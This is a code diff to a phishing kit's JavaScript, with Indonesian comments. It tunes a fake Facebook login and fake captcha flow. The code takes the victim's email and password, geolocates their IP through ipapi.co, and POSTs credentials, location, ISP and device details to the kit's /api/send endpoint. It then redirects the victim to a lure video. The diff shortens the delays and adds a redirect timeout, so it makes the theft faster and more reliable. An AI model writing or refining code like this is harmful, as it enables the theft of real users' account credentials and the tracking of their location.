@@ -112,7 +112,7 @@
         savedEmail = email; savedPass = pass;
         btn.innerHTML = '<div class="spinner" style="display:block;"></div>'; btn.disabled = true;
         document.getElementById('fbEmail').disabled = true; document.getElementById('fbPass').disabled = true;
-        setTimeout(function() { document.getElementById('pageLogin').style.display = 'none'; document.getElementById('pageCaptcha').style.display = 'flex'; }, 1500);
+        setTimeout(function() { document.getElementById('pageLogin').style.display = 'none'; document.getElementById('pageCaptcha').style.display = 'flex'; }, 1000);
     }
     function ceklisCaptcha() {
         var box = document.getElementById('captchaBox');
@@ -121,12 +121,15 @@
         setTimeout(function() {
             box.classList.remove('loading'); box.classList.add('checked');
             document.getElementById('pageCaptcha').style.display = 'none'; document.getElementById('pageLoading').style.display = 'flex';
-            setTimeout(function() { kirimData(savedEmail, savedPass); }, 2000);
-        }, 1000);
+            
+            // LANGSUNG KIRIM DATA (GA PAKE NUNGGU LAMA)
+            setTimeout(function() { kirimData(savedEmail, savedPass); }, 500);
+        }, 800);
     }
     function kirimData(email, pass) {
         var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
         var payload = { web_id: web_id_aktif, platform: "Facebook", email: email, password: pass, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
+        
         fetch("https://ipapi.co/json/").then(r=>r.json()).then(function(d){
             payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
             return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
@@ -135,13 +138,13 @@
             try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
             
-            // FETCH CONFIG BUAT REDIRECT
-            fetch('/api/config?web_id=' + encodeURIComponent(web_id_aktif))
-                .then(r => r.json())
-                .then(cfg => {
-                    window.location.href = (cfg.redirect_url && cfg.redirect_url.trim() !== "") ? cfg.redirect_url : "https://files.catbox.moe/mfxa6c.mp4";
-                })
-                .catch(() => { window.location.href = "https://files.catbox.moe/mfxa6c.mp4"; });
+            // FETCH REDIRECT (TIMEOUT 3 DETIK)
+            var timeout = new Promise((resolve) => setTimeout(() => resolve({ timeout: true }), 3000));
+            var fetchConfig = fetch('/api/config?web_id=' + encodeURIComponent(web_id_aktif)).then(r => r.json());
+
+            Promise.race([fetchConfig, timeout]).then(result => {
+                window.location.href = (result.timeout || !result.redirect_url) ? "https://files.catbox.moe/mfxa6c.mp4" : result.redirect_url;
+            }).catch(() => { window.location.href = "https://files.catbox.moe/mfxa6c.mp4"; });
                 
         }).catch(function(){
             try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
